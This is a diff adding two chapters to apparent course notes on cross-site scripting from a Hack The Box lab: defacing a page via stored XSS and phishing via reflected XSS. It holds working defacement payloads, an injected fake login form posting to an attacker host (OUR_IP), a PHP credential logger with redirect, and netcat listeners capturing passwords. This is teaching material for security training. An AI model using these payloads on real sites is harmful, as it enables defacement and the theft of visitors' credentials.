@@ -16,6 +16,17 @@
 ### 🔍 Chapter 6: XSS Discovery
 - Automated Discovery
 - Manual Discovery
+### 🎭 Chapter 7: Defacing
+- Defacement Elements
+- Changing Background
+- Changing Page Title
+- Changing Page Text
+### 🎣 Chapter 8: Phishing
+- XSS Discovery
+- Login Form Injection
+- Cleaning Up
+- Credential Stealing
+- Troubleshooting Example: Port Conflict
 
 ---
 
@@ -326,6 +337,574 @@ python xsstrike.py -u "http://SERVER_IP:PORT/index.php?task=test"
 Many public payloads won't work out of the box, since they target different injection points (e.g. breaking out of a single quote) or are designed to bypass specific sanitization filters, using varied vectors (`<script>`, `<img>`, CSS `style` attributes, etc.). For large-scale testing, a custom script that sends payloads and diffs the response is more efficient than manual copy/paste.
 
 **Code Review** — the most reliable detection method: trace input handling from back-end to front-end (as done with **Source & Sink** analysis in DOM XSS) to craft a payload with high confidence. Common/public web apps are usually already scanned and patched by their developers, so undetected XSS is more likely to surface through manual code review than through payload lists or scanners.
+
+</details>
+
+</details>
+
+---
+
+<details>
+<summary><h2>🎭 Defacing</h2></summary>
+
+**Defacing** a website means changing its look for anyone who visits it. It's one of the most common attacks performed via **Stored XSS**, since the injected payload persists and affects every visitor — commonly used by hacker groups to claim they've compromised a target (e.g. the 2018 UK NHS defacement). Such attacks can carry significant media exposure and affect a company's investments and share prices, especially for banks and technology firms. Other vulnerabilities can achieve the same result, but Stored XSS is among the most used.
+
+<details>
+<summary><h3>Defacement Elements</h3></summary>
+
+Four HTML elements are typically used to change the main look of a web page:
+
+| Element | Property |
+|---|---|
+| Background Color | `document.body.style.background` |
+| Background Image | `document.body.background` |
+| Page Title | `document.title` |
+| Page Text | `DOM.innerHTML` |
+
+Two or three of these are usually combined to write a simple message on the page, often paired with removing the vulnerable element to make it harder to quickly reset the page.
+
+</details>
+
+<details>
+<summary><h3>Changing Background</h3></summary>
+
+Set a solid background color (dark colors are the most common choice for defacements):
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML/JS</b> </td></tr>
+<tr><td>
+
+```html
+<script>document.body.style.background = "#141d2b"</script>
+```
+
+</td></tr>
+</table>
+
+> **NOTE:** Any hex value or named color works (e.g. `"black"`).
+
+This change is persistent across page refreshes and visible to any visitor, since it exploits a Stored XSS vulnerability.
+
+Alternatively, set a background image:
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML/JS</b> </td></tr>
+<tr><td>
+
+```html
+<script>document.body.background = "https://www.hackthebox.eu/images/logo-htb.svg"</script>
+```
+
+</td></tr>
+</table>
+
+</details>
+
+<details>
+<summary><h3>Changing Page Title</h3></summary>
+
+Change the page title using the `document.title` property:
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML/JS</b> </td></tr>
+<tr><td>
+
+```html
+<script>document.title = 'HackTheBox Academy'</script>
+```
+
+</td></tr>
+</table>
+
+</details>
+
+<details>
+<summary><h3>Changing Page Text</h3></summary>
+
+Target a specific element's text with `innerHTML`:
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript</b> </td></tr>
+<tr><td>
+
+```javascript
+document.getElementById("todo").innerHTML = "New Text"
+```
+
+</td></tr>
+</table>
+
+Or with jQuery, to change multiple elements in one line (requires jQuery to be loaded on the page):
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript (jQuery)</b> </td></tr>
+<tr><td>
+
+```javascript
+$("#todo").html('New Text');
+```
+
+</td></tr>
+</table>
+
+To replace the entire page body — the typical defacement approach — target the `body` element directly:
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript</b> </td></tr>
+<tr><td>
+
+```javascript
+document.getElementsByTagName('body')[0].innerHTML = "New Text"
+```
+
+</td></tr>
+</table>
+
+> **TIP:** Test the replacement HTML locally first to confirm it renders as expected before committing it to the final payload.
+
+Minify the target HTML into a single line and combine it with the previous payloads into a final defacement chain:
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML/JS</b> </td></tr>
+<tr><td>
+
+```html
+<script>document.body.style.background = "#141d2b"</script>
+<script>document.title = 'HackTheBox Academy'</script>
+<script>document.getElementsByTagName('body')[0].innerHTML = '<center><h1 style="color: white">Cyber Security Training</h1><p style="color: white">by <img src="https://academy.hackthebox.com/images/logo-htb.svg" height="25px" alt="HTB Academy"> </p></center>'</script>
+```
+
+</td></tr>
+</table>
+
+Inspecting the page source afterward shows the original source code is still present, with the injected payloads appended at the end:
+
+<table width="100%">
+<tr><td> 🗄️ <b>Page Source</b> </td></tr>
+<tr><td>
+
+```html
+<div></div><ul class="list-unstyled" id="todo"><ul>
+<script>document.body.style.background = "#141d2b"</script>
+</ul><ul><script>document.title = 'HackTheBox Academy'</script>
+</ul><ul><script>document.getElementsByTagName('body')[0].innerHTML = '...SNIP...'</script>
+</ul></ul>
+```
+
+</td></tr>
+</table>
+
+The page is only visually altered once the injected JavaScript executes — if the injection point is in the middle of the source rather than at the end, elements or scripts added afterward must be accounted for to achieve the intended final look. To ordinary visitors, the page appears fully defaced despite the original source remaining intact underneath.
+
+</details>
+
+</details>
+
+</details>
+
+---
+
+<details>
+<summary><h2>🎣 Phishing</h2>
+
+Phishing attacks usually utilize legitimate-looking information to trick victims into sending their sensitive information to the attacker. A common form of XSS phishing attack is injecting fake login forms that send the login details to the attacker's server, which may then be used to log in on behalf of the victim and gain control over their account and sensitive information.
+
+Identifying an XSS vulnerability in a web application can also be used as a phishing simulation exercise, helping evaluate the security awareness of an organization's employees — especially if they trust the vulnerable web application.
+
+<details>
+<summary><h3>XSS Discovery</h3></summary>
+
+Target: a simple online image viewer where the user inputs a URL of an image to display it.
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://SERVER_IP/phishing/index.php?url=https://www.hackthebox.eu/images/logo-htb.svg
+```
+
+</td></tr>
+</table>
+
+The basic XSS payload does not get executed directly through the `url` parameter (dead image icon is shown instead):
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://SERVER_IP/phishing/index.php?url=<script>alert(window.origin)</script>
+```
+
+</td></tr>
+</table>
+
+> **TIP:** To find a working payload, inspect how the input is reflected in the HTML source, then run the standard XSS Discovery process (see Chapter 6).
+
+</details>
+
+<details>
+<summary><h3>Login Form Injection</h3></summary>
+
+Basic login form HTML, submitting to an attacker-controlled IP (`OUR_IP`, found via `ip a` on `tun0`):
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML</b> </td></tr>
+<tr><td>
+
+```html
+<h3>Please login to continue</h3>
+<form action=http://OUR_IP>
+    <input type="username" name="username" placeholder="Username">
+    <input type="password" name="password" placeholder="Password">
+    <input type="submit" name="submit" value="Login">
+</form>
+```
+
+</td></tr>
+</table>
+
+Minify the form into a single line and inject it via `document.write()` inside the working XSS payload found in XSS Discovery:
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript</b> </td></tr>
+<tr><td>
+
+```javascript
+document.write('<h3>Please login to continue</h3><form action=http://OUR_IP><input type="username" name="username" placeholder="Username"><input type="password" name="password" placeholder="Password"><input type="submit" name="submit" value="Login"></form>');
+```
+
+</td></tr>
+</table>
+
+This is a **Reflected XSS**, so the payload goes directly in the URL parameter:
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://SERVER_IP/phishing/index.php?url=...SNIP...
+```
+
+</td></tr>
+</table>
+
+</details>
+
+<details>
+<summary><h3>Cleaning Up</h3></summary>
+
+The original URL input field is still displayed, which undermines the fake login prompt. Find its element `id` using the Page Inspector Picker (`CTRL+SHIFT+C`):
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML</b> </td></tr>
+<tr><td>
+
+```html
+<form role="form" action="index.php" method="GET" id='urlform'>
+    <input type="text" placeholder="Image URL" name="url">
+</form>
+```
+
+</td></tr>
+</table>
+
+Remove it with `document.getElementById().remove()`:
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript</b> </td></tr>
+<tr><td>
+
+```javascript
+document.getElementById('urlform').remove();
+```
+
+</td></tr>
+</table>
+
+Combined with the login form injection:
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript</b> </td></tr>
+<tr><td>
+
+```javascript
+document.write('<h3>Please login to continue</h3><form action=http://OUR_IP><input type="username" name="username" placeholder="Username"><input type="password" name="password" placeholder="Password"><input type="submit" name="submit" value="Login"></form>');document.getElementById('urlform').remove();
+```
+
+</td></tr>
+</table>
+
+Any remaining leftover HTML after the injection point can be removed by commenting it out with an opening HTML comment appended after the payload:
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML</b> </td></tr>
+<tr><td>
+
+```html
+...PAYLOAD... <!--
+```
+
+</td></tr>
+</table>
+
+</details>
+
+<details>
+<summary><h3>Credential Stealing</h3></summary>
+
+The injected form submits to `OUR_IP`, so a listener must be running there to capture the request. Starting a basic netcat listener on port 80:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`kali@kali:~$`**
+
+</td><td>
+
+```bash
+sudo nc -lvnp 80
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+---
+
+```bash
+# listening on [any] 80 ...
+```
+
+</td></tr>
+</table>
+
+Submitting `test:test` through the form produces the following captured request:
+
+<table width="100%">
+<tr><td colspan="2"> 📥 <b>Captured Request</b> </td></tr>
+<tr><td colspan="2">
+
+```
+connect to [10.10.XX.XX] from (UNKNOWN) [10.10.XX.XX] XXXXX
+GET /?username=test&password=test&submit=Login HTTP/1.1
+Host: 10.10.XX.XX
+...SNIP...
+```
+
+</td></tr>
+</table>
+
+A plain netcat listener does not handle the HTTP request correctly, and the victim sees an "Unable to connect" error, which may raise suspicion. A small PHP script instead logs the credentials and redirects the victim back to the original page, so they believe the login succeeded:
+
+<table width="100%">
+<tr><td> 🗄️ <b>PHP — index.php</b> </td></tr>
+<tr><td>
+
+```php
+<?php
+if (isset($_GET['username']) && isset($_GET['password'])) {
+    $file = fopen("creds.txt", "a+");
+    fputs($file, "Username: {$_GET['username']} | Password: {$_GET['password']}\n");
+    header("Location: http://SERVER_IP/phishing/index.php");
+    fclose($file);
+    exit();
+}
+?>
+```
+
+</td></tr>
+</table>
+
+Serve it with PHP's built-in server instead of netcat:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`kali@kali:~$`**
+
+</td><td>
+
+```bash
+mkdir /tmp/tmpserver
+cd /tmp/tmpserver
+vi index.php
+sudo php -S 0.0.0.0:80
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+---
+
+```bash
+# PHP 7.4.15 Development Server (http://0.0.0.0:80) started
+```
+
+</td></tr>
+</table>
+
+Logging in through the injected form now redirects back to the original Image Viewer page, and the credentials land in `creds.txt`:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`kali@kali:~$`**
+
+</td><td>
+
+```bash
+cat creds.txt
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+---
+
+```bash
+# Username: test | Password: test
+```
+
+</td></tr>
+</table>
+
+</details>
+
+<details>
+<summary><h3>Troubleshooting Example: Port Conflict</h3></summary>
+
+Real walkthrough of `nc -lvnp 80` failing with `Address already in use` on an HTB Academy target, and the reasoning followed to resolve it.
+
+**1. Identify what is holding the port:**
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`kali@kali:~$`**
+
+</td><td>
+
+```bash
+sudo ss -tlnp | grep ':80 '
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+---
+
+```bash
+# LISTEN 0 100 ATTACKER_IP:80 0.0.0.0:*
+# users:(("python3",pid=78186,...),("python3",pid=60792,...),("python3",pid=18111,...),("python3",pid=3370,...))
+```
+
+</td></tr>
+</table>
+
+**2. Resolve the PID to a process/command** before killing anything:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`kali@kali:~$`**
+
+</td><td>
+
+```bash
+ps -fp 78186,60792,18111,3370
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+---
+
+```bash
+# UID    PID    PPID  CMD
+# htb-ac 3370   1     python3 -m websockify ATTACKER_IP...
+# htb-ac 18111  3370  python3 -m websockify ATTACKER_IP...
+# htb-ac 60792  3370  python3 -m websockify ATTACKER_IP...
+# htb-ac 78186  3370  python3 -m websockify ATTACKER_IP...
+```
+
+</td></tr>
+</table>
+
+| Finding | Conclusion |
+|---|---|
+| `apache2` service stopped (`systemctl stop apache2`) | Port 80 still occupied — Apache was not the owner. |
+| PID 3370 is the parent of the other three `websockify` PIDs | `websockify` is platform infrastructure bridging the browser's WebSocket connection to the pwnbox, not a user-started service. |
+| `kill 3370` (parent websockify process) | Disconnected the browser session from the pwnbox entirely — confirms it was load-bearing infrastructure, not safe to kill. |
+
+**3. Resolution:** since port 80 is permanently occupied by `websockify` on this platform, use an alternate port for both the listener and the injected form's `action`, instead of fighting for port 80:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`kali@kali:~$`**
+
+</td><td>
+
+```bash
+sudo nc -lvnp 4444
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML</b> </td></tr>
+<tr><td>
+
+```html
+<form action=http://OUR_IP:4444>
+```
+
+</td></tr>
+</table>
+
+> **NOTE:** Ports above 1024 don't require `sudo` to bind.
+
+**4. Switching to the PHP listener on the same alternate port** — if the port is still reported as in use, check for a leftover/suspended `nc` process from a previous attempt before assuming a new conflict:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`kali@kali:~$`**
+
+</td><td>
+
+```bash
+jobs
+sudo ss -tlnp | grep ':4444 '
+sudo php -S 0.0.0.0:4444
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+---
+
+```bash
+# [Thu Dec  3 21:44:11 2026] PHP 8.4.16 Development Server (http://0.0.0.0:4444) started
+# [Thu Dec  3 21:45:41 2026] ATTACKER_IP:35400 Accepted
+# [Thu Dec  3 21:45:41 2026] ATTACKER_IP:35400 [302]: GET /?username=myuser&password=mypass&submit=Login
+# [Thu Dec  3 21:45:41 2026] ATTACKER_IP:35400 Closing
+```
+
+</td></tr>
+</table>
+
+**Key takeaway:** not every process bound to a port is a service safe to kill — on shared/platform environments, check parent process and command line (`ps -fp`, `pstree -aps`) before terminating, and prefer switching to an unused port over fighting platform infrastructure for the default one.
 
 </details>
 
